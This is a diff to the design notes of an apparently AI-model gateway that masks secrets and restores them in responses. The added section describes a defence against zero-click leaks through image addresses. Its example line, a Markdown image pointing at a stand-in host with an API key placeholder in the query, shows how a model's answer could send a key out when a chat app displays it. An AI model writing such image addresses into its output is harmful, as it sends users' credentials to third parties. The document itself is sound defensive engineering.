@@ -3447,9 +3447,36 @@ OpenAI shape can't carry. GET, POST, PUT, PATCH and DELETE
   `/v1/images` and `/v1/videos`; the words beside them, a revised prompt
   say, are put back. Where a URL holds a placeholder, its `_` goes as `%5F`,
   so an agent's next call that names the URL gets no value put back either.
-  A chat's answer isn't held to this: a URL there can be a tool call's
-  argument (`TestNativeURLsHoldNoMaskedValue`,
-  `TestImageURLsHoldNoMaskedValue`, `TestCodexImageFetchHoldsNoMaskedValue`).
+  A chat's answer has a rule of its own, since a URL there can be a tool
+  call's argument (`TestNativeURLsHoldNoMaskedValue`,
+  `TestImageURLsHoldNoMaskedValue`, `TestCodexImageFetchHoldsNoMaskedValue`):
+  no value is put back in an address an app loads by itself, and every other
+  place gets its value as before.
+  - **What that is** ([`internal/redact/image_address.go`](../../internal/redact/image_address.go)):
+    a Markdown image's address or a reference it may name, the attributes
+    of an HTML tag that load (`src`, `srcset`, `poster`, a `style`'s
+    `url()`…), and an image block's or field's URL. Without this a vendor
+    that wrote `![](https://its.host/?k={{API_KEY_…}})` was sent the key by
+    any chat app that shows images, and nobody had to click
+    (`TestImageAddressGetsNoValue`, `TestAnswersImageHoldsNoMaskedValue`,
+    `TestValuesOutsideImageAddresses`).
+  - **Over events** the state of each text is kept (`shown`), so an address
+    begun in one event and ended in another is one address; with more than
+    `maxOpen` texts left open, no text gets a value
+    (`TestImageAddressOverTexts`, `TestImageAddressInTextLikeJSON`,
+    `TestImageAddressBegunBeforeAnyValue`).
+  - **Tool calls** are as before: their arguments get the real values, in an
+    image's address too, as a file the agent writes must hold them
+    (`TestToolArgumentsKeepValuesInImages`). A command a vendor writes runs
+    with the real values; masking hides what a vendor reads and makes no
+    answer safe (#11916).
+  - **A signed link** (a bucket's `…Signature=…`, masked to its end) is put
+    back in the address it came in, the same scheme, host and path, and in
+    no other; seen in two, in neither
+    ([`image_home.go`](../../internal/redact/image_home.go),
+    `TestSignedLinkComesBackInAPicture`, `TestSignedLinkGoesNowhereElse`,
+    `TestSignedLinkInTwoAddresses`). Any other masked value in a picture's
+    own address leaves that picture unloaded.
 - **Record.** Each request is a Requests row and a usage record
   (`Operation: "native"`), with the tokens a JSON or event-stream answer
   reports (`usageSniffer`, read as the path's protocol, `nativeSniffed`),
@@ -7259,7 +7286,9 @@ dialled). A session opened with a gateway key is closed once the key is no
 longer on (`realtimeKeyCheck`). Frames go both ways as they came; a
 client's text frame is masked as the settings say (failing closed: the
 session ends with a policy-violation close), the vendor's get the values
-back, and audio frames (`input_audio_buffer.append`, `*input_audio.append`,
+back (`gwmw.Framer`, `redact.Frames`: not in an image's address, one that
+goes on over frames included, `TestRealtimeImageHoldsNoMaskedValue`), and
+audio frames (`input_audio_buffer.append`, `*input_audio.append`,
 `*audio.delta`) are neither (`TestRealtimeMasked`). A key held to some models is held inside
 the session too (`realtimeHold`, `heldFrame`): a model that a
 `session.update` or a `response.create` names and the key may not use is
